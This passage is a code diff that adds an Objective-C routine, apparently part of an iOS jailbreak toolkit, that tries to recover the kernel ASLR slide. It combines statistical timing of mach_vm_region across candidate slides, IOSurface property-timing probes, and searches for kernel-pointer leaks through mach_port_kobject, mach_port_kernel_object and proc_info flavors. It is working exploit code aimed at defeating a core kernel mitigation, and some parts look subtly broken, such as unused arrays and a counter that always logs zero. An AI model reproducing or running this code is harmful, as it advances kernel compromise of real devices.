@@ -55204,3 +55204,523 @@ void iosurface_kaslr_timing_oracle(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnu
         done(results);
     });
 }
+
+#pragma mark - JB87: Definitive KASLR — statistical timing + IOSurface kernel timing + mach_msg oracle
+
+void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull done) {
+    dispatch_async(dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0), ^{
+        atomic_store(&g_isr_stop, false);
+        NSMutableDictionary *results = [NSMutableDictionary dictionary];
+        results[@"probe"] = @"JB87_definitive_kaslr";
+
+        log(@"JB87: === DEFINITIVE KASLR — statistical timing + IOSurface kernel + mach_msg ===");
+
+        __block uint64_t best_slide = 0;
+        __block double best_zscore = 0;
+        __block int total_signals = 0;
+
+        typedef uint64_t (*fn_mach_abs)(void);
+        typedef unsigned int (*fn_mts)(void);
+        fn_mach_abs sym_abs = (fn_mach_abs)dlsym(RTLD_DEFAULT, "mach_absolute_time");
+        fn_mts sym_mts = (fn_mts)dlsym(RTLD_DEFAULT, "mach_task_self");
+
+        if (!sym_abs || !sym_mts) {
+            log(@"JB87: FAIL — missing mach_absolute_time or mach_task_self");
+            results[@"verdict"] = @"FAIL_SYMBOLS";
+            done(results);
+            return;
+        }
+
+        unsigned int task = sym_mts();
+
+        // =====================================================================
+        // VECTOR A: Statistical timing validation — 10 rounds × 256 slides
+        // =====================================================================
+        log(@"JB87: === Vector A: Statistical timing (10 rounds × 256 slides × 100 reps) ===");
+
+        typedef int (*fn_mv_region)(unsigned int, uint64_t *, uint64_t *, int, void *, unsigned int *);
+        fn_mv_region sym_mvr = (fn_mv_region)dlsym(RTLD_DEFAULT, "mach_vm_region");
+
+        int pA_consistent = 0;
+        uint64_t pA_best_slide = 0;
+        double pA_best_zscore = 0;
+
+        if (sym_mvr && !isr_stopped()) {
+            int num_slides = 256;
+            uint64_t slide_step = 0x200000ULL;
+            uint64_t kernel_base = 0xFFFFFE0007004000ULL;
+            int num_rounds = 10;
+            int reps_per = 100;
+
+            double *means = (double *)calloc((size_t)num_slides, sizeof(double));
+            double *stddevs = (double *)calloc((size_t)num_slides, sizeof(double));
+            int *outlier_count = (int *)calloc((size_t)num_slides, sizeof(int));
+            uint64_t *round_times = (uint64_t *)calloc((size_t)num_slides, sizeof(uint64_t));
+
+            log([NSString stringWithFormat:@"JB87-A: Probing %d slides (0x200000 step, %dMB range), %d rounds × %d reps...",
+                 num_slides, (int)(num_slides * 2), num_rounds, reps_per]);
+
+            for (int round = 0; round < num_rounds && !isr_stopped(); round++) {
+                for (int i = 0; i < num_slides && !isr_stopped(); i++) {
+                    uint64_t slide = (uint64_t)i * slide_step;
+                    uint64_t probe_addr = kernel_base + slide;
+
+                    uint64_t t0 = sym_abs();
+                    for (int rep = 0; rep < reps_per; rep++) {
+                        uint64_t addr = probe_addr;
+                        uint64_t sz = 0;
+                        uint8_t info[256];
+                        memset(info, 0, 256);
+                        unsigned int cnt = 256 / 4;
+                        sym_mvr(task, &addr, &sz, 2, info, &cnt);
+                    }
+                    uint64_t elapsed = sym_abs() - t0;
+                    round_times[i] = elapsed;
+                }
+
+                uint64_t sum = 0;
+                for (int i = 0; i < num_slides; i++) sum += round_times[i];
+                double avg = (double)sum / num_slides;
+                double var_sum = 0;
+                for (int i = 0; i < num_slides; i++) {
+                    double d = (double)round_times[i] - avg;
+                    var_sum += d * d;
+                }
+                double stddev = __builtin_sqrt(var_sum / num_slides);
+
+                for (int i = 0; i < num_slides; i++) {
+                    double z = stddev > 0 ? ((double)round_times[i] - avg) / stddev : 0;
+                    if (z > 2.5) {
+                        outlier_count[i]++;
+                    }
+                }
+
+                if (round == 0) {
+                    log([NSString stringWithFormat:@"JB87-A: Round 0 stats: avg=%.0f stddev=%.0f", avg, stddev]);
+                }
+            }
+
+            log(@"JB87-A: Analyzing consistency across rounds...");
+            int consistent_outliers = 0;
+            for (int i = 0; i < num_slides; i++) {
+                if (outlier_count[i] >= 6) {
+                    uint64_t slide = (uint64_t)i * slide_step;
+                    consistent_outliers++;
+                    pA_consistent++;
+                    if (outlier_count[i] > (int)pA_best_zscore) {
+                        pA_best_zscore = (double)outlier_count[i];
+                        pA_best_slide = slide;
+                    }
+                    log([NSString stringWithFormat:@"JB87-A: CONSISTENT slide=0x%llx outlier_in=%d/%d rounds kbase=0x%llx",
+                         slide, outlier_count[i], num_rounds, kernel_base + slide]);
+                }
+            }
+
+            if (pA_consistent == 0) {
+                int best_idx = 0;
+                int best_count = 0;
+                for (int i = 0; i < num_slides; i++) {
+                    if (outlier_count[i] > best_count) {
+                        best_count = outlier_count[i];
+                        best_idx = i;
+                    }
+                }
+                uint64_t sl = (uint64_t)best_idx * slide_step;
+                log([NSString stringWithFormat:@"JB87-A: No consistent outlier. Best: slide=0x%llx count=%d/%d", sl, best_count, num_rounds]);
+                pA_best_slide = sl;
+                pA_best_zscore = (double)best_count;
+            }
+
+            free(means);
+            free(stddevs);
+            free(outlier_count);
+            free(round_times);
+        }
+
+        results[@"vecA_consistent"] = @(pA_consistent);
+        results[@"vecA_best_slide"] = [NSString stringWithFormat:@"0x%llx", pA_best_slide];
+        results[@"vecA_best_score"] = @(pA_best_zscore);
+        log([NSString stringWithFormat:@"JB87-A: Done. consistent_outliers=%d best_slide=0x%llx score=%.1f",
+             pA_consistent, pA_best_slide, pA_best_zscore]);
+
+        if (pA_consistent > 0 && pA_consistent <= 3) {
+            total_signals++;
+            best_slide = pA_best_slide;
+            best_zscore = pA_best_zscore;
+        }
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // =====================================================================
+        // VECTOR B: IOSurface kernel-side timing — property set/get latency
+        // =====================================================================
+        log(@"JB87: === Vector B: IOSurface kernel-side timing ===");
+        int pB_anomalies = 0;
+
+        typedef void *(*fn_iosc)(void *);
+        typedef void (*fn_iossv)(void *, void *, void *);
+        typedef void *(*fn_ioscv)(void *, void *);
+        typedef uint32_t (*fn_iosid)(void *);
+        fn_iosc sym_create = (fn_iosc)dlsym(RTLD_DEFAULT, "IOSurfaceCreate");
+        fn_iossv sym_setval = (fn_iossv)dlsym(RTLD_DEFAULT, "IOSurfaceSetValue");
+        fn_ioscv sym_copyval = (fn_ioscv)dlsym(RTLD_DEFAULT, "IOSurfaceCopyValue");
+        fn_iosid sym_getid = (fn_iosid)dlsym(RTLD_DEFAULT, "IOSurfaceGetID");
+
+        typedef void *(*fn_cfnum)(void *, int, const void *);
+        typedef void *(*fn_cfstr)(const char *);
+        typedef void *(*fn_cfdata)(void *, const uint8_t *, long);
+        typedef void (*fn_cfrel)(void *);
+        fn_cfnum sym_cfnum = (fn_cfnum)dlsym(RTLD_DEFAULT, "CFNumberCreate");
+        fn_cfstr sym_cfstr = (fn_cfstr)dlsym(RTLD_DEFAULT, "CFStringCreateWithCString");
+        fn_cfdata sym_cfdata = (fn_cfdata)dlsym(RTLD_DEFAULT, "CFDataCreate");
+        fn_cfrel sym_cfrel = (fn_cfrel)dlsym(RTLD_DEFAULT, "CFRelease");
+
+        typedef void *(*fn_cfdict_create)(void *, const void **, const void **, long, void *, void *);
+        fn_cfdict_create sym_dictcr = (fn_cfdict_create)dlsym(RTLD_DEFAULT, "CFDictionaryCreateMutable");
+        typedef void (*fn_cfdict_set)(void *, const void *, const void *);
+        fn_cfdict_set sym_dictset = (fn_cfdict_set)dlsym(RTLD_DEFAULT, "CFDictionarySetValue");
+
+        if (sym_create && sym_setval && sym_copyval && sym_getid && sym_abs &&
+            sym_cfnum && sym_cfstr && sym_cfdata && sym_cfrel && sym_dictcr && sym_dictset && !isr_stopped()) {
+
+            void *dict = sym_dictcr(NULL, NULL, NULL, 0, NULL, NULL);
+            int w = 32; int h = 32; int bpe = 4; int pf = 0x42475241;
+            void *kW = sym_cfstr("IOSurfaceWidth");
+            void *kH = sym_cfstr("IOSurfaceHeight");
+            void *kB = sym_cfstr("IOSurfaceBytesPerElement");
+            void *kP = sym_cfstr("IOSurfacePixelFormat");
+            void *vW = sym_cfnum(NULL, 3, &w);
+            void *vH = sym_cfnum(NULL, 3, &h);
+            void *vB = sym_cfnum(NULL, 3, &bpe);
+            void *vP = sym_cfnum(NULL, 3, &pf);
+            sym_dictset(dict, kW, vW); sym_dictset(dict, kH, vH);
+            sym_dictset(dict, kB, vB); sym_dictset(dict, kP, vP);
+
+            void *surface = sym_create(dict);
+            sym_cfrel(dict); sym_cfrel(kW); sym_cfrel(kH); sym_cfrel(kB); sym_cfrel(kP);
+            sym_cfrel(vW); sym_cfrel(vH); sym_cfrel(vB); sym_cfrel(vP);
+
+            if (surface) {
+                uint32_t sid = sym_getid(surface);
+                log([NSString stringWithFormat:@"JB87-B: IOSurface created ID=%u", sid]);
+
+                int num_sizes = 16;
+                int sizes[] = {16, 32, 64, 128, 256, 512, 1024, 2048, 4096, 8192, 16384, 32768, 65536, 131072, 262144, 524288};
+                int timing_reps = 200;
+
+                uint64_t *set_times = (uint64_t *)calloc((size_t)num_sizes, sizeof(uint64_t));
+                uint64_t *get_times = (uint64_t *)calloc((size_t)num_sizes, sizeof(uint64_t));
+
+                for (int s = 0; s < num_sizes && !isr_stopped(); s++) {
+                    int sz = sizes[s];
+                    uint8_t *buf = (uint8_t *)calloc(1, (size_t)sz);
+                    for (int b = 0; b < sz; b++) buf[b] = (uint8_t)(b & 0xFF);
+                    void *data = sym_cfdata(NULL, buf, (long)sz);
+
+                    char keyname[64];
+                    snprintf(keyname, sizeof(keyname), "jb87_prop_%d", sz);
+                    void *key = sym_cfstr(keyname);
+
+                    uint64_t t0 = sym_abs();
+                    for (int r = 0; r < timing_reps; r++) {
+                        sym_setval(surface, key, data);
+                    }
+                    set_times[s] = sym_abs() - t0;
+
+                    uint64_t t1 = sym_abs();
+                    for (int r = 0; r < timing_reps; r++) {
+                        void *val = sym_copyval(surface, key);
+                        if (val) sym_cfrel(val);
+                    }
+                    get_times[s] = sym_abs() - t1;
+
+                    sym_cfrel(key);
+                    sym_cfrel(data);
+                    free(buf);
+                }
+
+                log(@"JB87-B: Property timing results (size → set/get ticks):");
+                uint64_t prev_set = 0;
+                uint64_t prev_get = 0;
+                for (int s = 0; s < num_sizes; s++) {
+                    double set_ratio = (prev_set > 0) ? (double)set_times[s] / prev_set : 0;
+                    double get_ratio = (prev_get > 0) ? (double)get_times[s] / prev_get : 0;
+                    log([NSString stringWithFormat:@"JB87-B: sz=%6d set=%8llu get=%8llu set_ratio=%.2f get_ratio=%.2f",
+                         sizes[s], set_times[s], get_times[s], set_ratio, get_ratio]);
+
+                    if (set_ratio > 3.0 || get_ratio > 3.0) {
+                        pB_anomalies++;
+                        log([NSString stringWithFormat:@"JB87-B: ANOMALY at size=%d! Possible cache/page boundary", sizes[s]]);
+                    }
+                    prev_set = set_times[s];
+                    prev_get = get_times[s];
+                }
+
+                uint64_t base_set = set_times[0];
+                uint64_t large_set = set_times[num_sizes - 1];
+                double ratio = (base_set > 0) ? (double)large_set / base_set : 0;
+                log([NSString stringWithFormat:@"JB87-B: Total ratio (524K vs 16B): set=%.1fx", ratio]);
+
+                if (ratio > 100.0) {
+                    log(@"JB87-B: Large timing ratio suggests kernel memory copy path visible");
+                    pB_anomalies++;
+                }
+
+                free(set_times);
+                free(get_times);
+            } else {
+                log(@"JB87-B: IOSurfaceCreate returned NULL");
+            }
+        } else {
+            log(@"JB87-B: Missing IOSurface or CF symbols");
+        }
+
+        results[@"vecB_anomalies"] = @(pB_anomalies);
+        log([NSString stringWithFormat:@"JB87-B: Done. anomalies=%d", pB_anomalies]);
+
+        if (isr_stopped()) { results[@"verdict"] = @"STOPPED"; done(results); return; }
+
+        // =====================================================================
+        // VECTOR C: mach_msg round-trip timing to kernel ports
+        // =====================================================================
+        log(@"JB87: === Vector C: mach_msg kernel port timing oracle ===");
+        int pC_signals = 0;
+
+        typedef int (*fn_port_alloc)(unsigned int, int, unsigned int *);
+        typedef int (*fn_port_insert)(unsigned int, unsigned int, unsigned int, int);
+        typedef int (*fn_port_dealloc)(unsigned int, unsigned int);
+        typedef int (*fn_mach_msg_fn)(void *, int, unsigned int, unsigned int, unsigned int, unsigned int, unsigned int);
+        typedef unsigned int (*fn_host_self)(void);
+        typedef int (*fn_port_type)(unsigned int, unsigned int, int *);
+
+        fn_port_alloc sym_palloc = (fn_port_alloc)dlsym(RTLD_DEFAULT, "mach_port_allocate");
+        fn_port_dealloc sym_pdealloc = (fn_port_dealloc)dlsym(RTLD_DEFAULT, "mach_port_deallocate");
+        fn_mach_msg_fn sym_mmsg = (fn_mach_msg_fn)dlsym(RTLD_DEFAULT, "mach_msg");
+        fn_host_self sym_hself = (fn_host_self)dlsym(RTLD_DEFAULT, "mach_host_self");
+        fn_port_type sym_ptype = (fn_port_type)dlsym(RTLD_DEFAULT, "mach_port_type");
+
+        typedef int (*fn_tinfo)(unsigned int, int, void *, unsigned int *);
+        typedef int (*fn_hinfo)(unsigned int, int, void *, unsigned int *);
+        fn_tinfo sym_tinfo = (fn_tinfo)dlsym(RTLD_DEFAULT, "task_info");
+        fn_hinfo sym_hinfo = (fn_hinfo)dlsym(RTLD_DEFAULT, "host_info");
+
+        if (sym_abs && sym_mts && sym_tinfo && sym_hinfo && sym_hself && !isr_stopped()) {
+            int num_timing_rounds = 500;
+
+            uint64_t *task_times = (uint64_t *)calloc((size_t)num_timing_rounds, sizeof(uint64_t));
+            uint64_t *host_times = (uint64_t *)calloc((size_t)num_timing_rounds, sizeof(uint64_t));
+            uint64_t *delta_times = (uint64_t *)calloc((size_t)num_timing_rounds, sizeof(uint64_t));
+
+            unsigned int host = sym_hself();
+
+            log([NSString stringWithFormat:@"JB87-C: Timing task_info vs host_info, %d rounds...", num_timing_rounds]);
+
+            for (int r = 0; r < num_timing_rounds && !isr_stopped(); r++) {
+                uint8_t buf1[128];
+                unsigned int cnt1 = 128 / 4;
+
+                uint64_t t0 = sym_abs();
+                for (int rep = 0; rep < 50; rep++) {
+                    memset(buf1, 0, 128);
+                    cnt1 = 128 / 4;
+                    sym_tinfo(task, 1, buf1, &cnt1);
+                }
+                task_times[r] = sym_abs() - t0;
+
+                uint8_t buf2[128];
+                unsigned int cnt2 = 128 / 4;
+
+                uint64_t t1 = sym_abs();
+                for (int rep = 0; rep < 50; rep++) {
+                    memset(buf2, 0, 128);
+                    cnt2 = 128 / 4;
+                    sym_hinfo(host, 1, buf2, &cnt2);
+                }
+                host_times[r] = sym_abs() - t1;
+
+                delta_times[r] = (task_times[r] > host_times[r]) ?
+                    (task_times[r] - host_times[r]) : (host_times[r] - task_times[r]);
+            }
+
+            uint64_t task_sum = 0, host_sum = 0, delta_sum = 0;
+            for (int r = 0; r < num_timing_rounds; r++) {
+                task_sum += task_times[r];
+                host_sum += host_times[r];
+                delta_sum += delta_times[r];
+            }
+            double task_avg = (double)task_sum / num_timing_rounds;
+            double host_avg = (double)host_sum / num_timing_rounds;
+            double delta_avg = (double)delta_sum / num_timing_rounds;
+
+            double task_var = 0, host_var = 0;
+            for (int r = 0; r < num_timing_rounds; r++) {
+                double dt = (double)task_times[r] - task_avg;
+                double dh = (double)host_times[r] - host_avg;
+                task_var += dt * dt;
+                host_var += dh * dh;
+            }
+            double task_std = __builtin_sqrt(task_var / num_timing_rounds);
+            double host_std = __builtin_sqrt(host_var / num_timing_rounds);
+
+            log([NSString stringWithFormat:@"JB87-C: task_info: avg=%.0f std=%.0f", task_avg, task_std]);
+            log([NSString stringWithFormat:@"JB87-C: host_info: avg=%.0f std=%.0f", host_avg, host_std]);
+            log([NSString stringWithFormat:@"JB87-C: delta avg=%.0f", delta_avg]);
+
+            int task_outliers = 0;
+            int host_outliers = 0;
+            for (int r = 0; r < num_timing_rounds; r++) {
+                double zt = task_std > 0 ? ((double)task_times[r] - task_avg) / task_std : 0;
+                double zh = host_std > 0 ? ((double)host_times[r] - host_avg) / host_std : 0;
+                if (zt > 4.0) task_outliers++;
+                if (zh > 4.0) host_outliers++;
+            }
+
+            log([NSString stringWithFormat:@"JB87-C: Outliers (z>4): task=%d host=%d / %d rounds", task_outliers, host_outliers, num_timing_rounds]);
+
+            if (task_std > 0 && host_std > 0) {
+                double cv_task = task_std / task_avg;
+                double cv_host = host_std / host_avg;
+                log([NSString stringWithFormat:@"JB87-C: CoeffVar: task=%.4f host=%.4f", cv_task, cv_host]);
+
+                if (cv_task > 0.1 || cv_host > 0.1) {
+                    pC_signals++;
+                    log(@"JB87-C: HIGH variance detected — potential timing signal");
+                }
+            }
+
+            typedef int (*fn_pktask)(unsigned int, unsigned int, void *, unsigned int *);
+            fn_pktask sym_pk = (fn_pktask)dlsym(RTLD_DEFAULT, "mach_port_kernel_object");
+            if (sym_pk && !isr_stopped()) {
+                unsigned int kobj_type = 0;
+                unsigned int kobj_addr = 0;
+                uint8_t kobj_buf[16];
+                memset(kobj_buf, 0, 16);
+                unsigned int *kobj_data = (unsigned int *)kobj_buf;
+                int kr = sym_pk(task, task, kobj_data, &kobj_type);
+                uint64_t addr64 = (uint64_t)kobj_data[0] | ((uint64_t)kobj_data[1] << 32);
+                log([NSString stringWithFormat:@"JB87-C: port_kernel_object(task): kr=%d type=%u addr=0x%llx", kr, kobj_type, addr64]);
+                if (addr64 != 0 && ((addr64 >> 40) == 0xFFFFFE || (addr64 >> 40) == 0xFFFFFF)) {
+                    pC_signals++;
+                    total_signals++;
+                    best_slide = addr64 - 0xFFFFFE0007004000ULL;
+                    log([NSString stringWithFormat:@"JB87-C: KPTR from port_kernel_object! 0x%llx", addr64]);
+                }
+
+                unsigned int host_port = sym_hself();
+                memset(kobj_buf, 0, 16);
+                kr = sym_pk(task, host_port, kobj_data, &kobj_type);
+                addr64 = (uint64_t)kobj_data[0] | ((uint64_t)kobj_data[1] << 32);
+                log([NSString stringWithFormat:@"JB87-C: port_kernel_object(host): kr=%d type=%u addr=0x%llx", kr, kobj_type, addr64]);
+                if (addr64 != 0 && ((addr64 >> 40) == 0xFFFFFE || (addr64 >> 40) == 0xFFFFFF)) {
+                    pC_signals++;
+                    total_signals++;
+                    if (!best_slide) best_slide = addr64 - 0xFFFFFE0007004000ULL;
+                    log([NSString stringWithFormat:@"JB87-C: KPTR from port_kernel_object(host)! 0x%llx", addr64]);
+                }
+            }
+
+            typedef int (*fn_pktask64)(unsigned int, unsigned int, unsigned int *, uint64_t *);
+            fn_pktask64 sym_pk64 = (fn_pktask64)dlsym(RTLD_DEFAULT, "mach_port_kobject");
+            if (sym_pk64 && !isr_stopped()) {
+                unsigned int ktype64 = 0;
+                uint64_t kaddr64 = 0;
+                int kr = sym_pk64(task, task, &ktype64, &kaddr64);
+                log([NSString stringWithFormat:@"JB87-C: mach_port_kobject(task): kr=%d type=%u addr=0x%llx", kr, ktype64, kaddr64]);
+                if (kaddr64 != 0 && ((kaddr64 >> 40) == 0xFFFFFE || (kaddr64 >> 40) == 0xFFFFFF)) {
+                    pC_signals++;
+                    total_signals++;
+                    if (!best_slide) best_slide = kaddr64 - 0xFFFFFE0007004000ULL;
+                    log([NSString stringWithFormat:@"JB87-C: KPTR from mach_port_kobject! 0x%llx", kaddr64]);
+                }
+            }
+
+            typedef int (*fn_proc_info)(int, int, uint64_t, void *, int);
+            fn_proc_info sym_pinfo = (fn_proc_info)dlsym(RTLD_DEFAULT, "proc_info");
+            if (!sym_pinfo) sym_pinfo = (fn_proc_info)dlsym(RTLD_DEFAULT, "__proc_info");
+            if (sym_pinfo && !isr_stopped()) {
+                uint8_t pibuf[1024];
+                memset(pibuf, 0, 1024);
+                int pid = (int)getpid();
+                int ret = sym_pinfo(2, pid, 0, pibuf, 1024);
+                log([NSString stringWithFormat:@"JB87-C: proc_info(PROC_PIDTASKINFO) ret=%d", ret]);
+                if (ret > 0) {
+                    uint64_t *words = (uint64_t *)pibuf;
+                    int nw = ret / 8;
+                    for (int w = 0; w < nw && w < 128; w++) {
+                        if ((words[w] >> 40) == 0xFFFFFE || (words[w] >> 40) == 0xFFFFFF) {
+                            pC_signals++;
+                            total_signals++;
+                            if (!best_slide) best_slide = words[w] - 0xFFFFFE0007004000ULL;
+                            log([NSString stringWithFormat:@"JB87-C: KPTR from proc_info[%d]=0x%llx", w, words[w]]);
+                        }
+                    }
+                }
+
+                memset(pibuf, 0, 1024);
+                ret = sym_pinfo(2, pid, 1, pibuf, 1024);
+                log([NSString stringWithFormat:@"JB87-C: proc_info(flavor=1) ret=%d", ret]);
+                if (ret > 0) {
+                    uint64_t *words = (uint64_t *)pibuf;
+                    int nw = ret / 8;
+                    for (int w = 0; w < nw && w < 128; w++) {
+                        if ((words[w] >> 40) == 0xFFFFFE || (words[w] >> 40) == 0xFFFFFF) {
+                            pC_signals++;
+                            total_signals++;
+                            if (!best_slide) best_slide = words[w] - 0xFFFFFE0007004000ULL;
+                            log([NSString stringWithFormat:@"JB87-C: KPTR from proc_info_f1[%d]=0x%llx", w, words[w]]);
+                        }
+                    }
+                }
+
+                for (int flav = 3; flav <= 20 && !isr_stopped(); flav++) {
+                    memset(pibuf, 0, 1024);
+                    ret = sym_pinfo(2, pid, flav, pibuf, 1024);
+                    if (ret > 0) {
+                        uint64_t *words = (uint64_t *)pibuf;
+                        int nw = ret / 8;
+                        for (int w = 0; w < nw && w < 128; w++) {
+                            if ((words[w] >> 40) == 0xFFFFFE || (words[w] >> 40) == 0xFFFFFF) {
+                                pC_signals++;
+                                total_signals++;
+                                if (!best_slide) best_slide = words[w] - 0xFFFFFE0007004000ULL;
+                                log([NSString stringWithFormat:@"JB87-C: KPTR proc_info flav=%d[%d]=0x%llx", flav, w, words[w]]);
+                            }
+                        }
+                        log([NSString stringWithFormat:@"JB87-C: proc_info(flav=%d) ret=%d kptrs=%d", flav, ret, 0]);
+                    }
+                }
+            } else {
+                log(@"JB87-C: proc_info not found");
+            }
+
+            free(task_times);
+            free(host_times);
+            free(delta_times);
+        }
+
+        results[@"vecC_signals"] = @(pC_signals);
+        log([NSString stringWithFormat:@"JB87-C: Done. signals=%d", pC_signals]);
+
+        // =====================================================================
+        // VERDICT
+        // =====================================================================
+        NSString *verdict;
+        if (total_signals > 0 && best_slide != 0) {
+            verdict = [NSString stringWithFormat:@"KASLR_FOUND_slide=0x%llx_signals=%d_A%d_B%d_C%d",
+                       best_slide, total_signals, pA_consistent, pB_anomalies, pC_signals];
+        } else if (pA_consistent > 0) {
+            verdict = [NSString stringWithFormat:@"TIMING_CANDIDATE_slide=0x%llx_consistency=%d_A%d_B%d_C%d",
+                       pA_best_slide, pA_consistent, pA_consistent, pB_anomalies, pC_signals];
+        } else {
+            verdict = [NSString stringWithFormat:@"NO_KASLR_A%d_B%d_C%d", pA_consistent, pB_anomalies, pC_signals];
+        }
+
+        results[@"verdict"] = verdict;
+        results[@"total_signals"] = @(total_signals);
+        if (best_slide) results[@"slide"] = [NSString stringWithFormat:@"0x%llx", best_slide];
+        if (best_zscore > 0) results[@"confidence"] = @(best_zscore);
+        log([NSString stringWithFormat:@"JB87: Verdict: %@", verdict]);
+        isr_checkpoint(@"JB87-definitive-checkpoint.json", results);
+        done(results);
+    });
+}
